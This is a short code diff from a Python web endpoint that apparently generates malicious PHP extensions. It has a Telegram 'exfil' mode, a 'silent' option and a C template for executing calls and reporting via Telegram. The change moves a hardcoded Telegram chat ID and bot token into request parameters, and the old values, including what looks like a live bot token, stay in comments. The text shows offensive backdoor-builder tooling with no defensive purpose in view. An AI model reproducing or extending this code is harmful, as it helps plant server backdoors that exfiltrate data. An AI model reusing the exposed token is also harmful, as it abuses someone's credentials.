@@ -125,8 +125,12 @@ def generate_extension():
         function_required = ''
         extra_functionality = ''
         extra_includes = ''
-        telegram_chat_id = '684358481'
-        telegram_bot_token = 'bot8696463390:AAEymjWyzzPDfcOFXbI_lkGvMIaOKJBz_TU'
+        
+        if exfil == "telegram_debug" or exfil == "telegram":
+            telegram_chat_id = request.args.get("telegram_chat_id")
+            # telegram_chat_id = '684358481'
+            telegram_bot_token = request.args.get("telegram_bot_token")
+            # telegram_bot_token = 'bot8696463390:AAEymjWyzzPDfcOFXbI_lkGvMIaOKJBz_TU'
 
         if request.args.get("silent", "false").lower() == "false": 
             extra_functionality_template = 'php_extensions/https/https_exec_call_telegram.c'
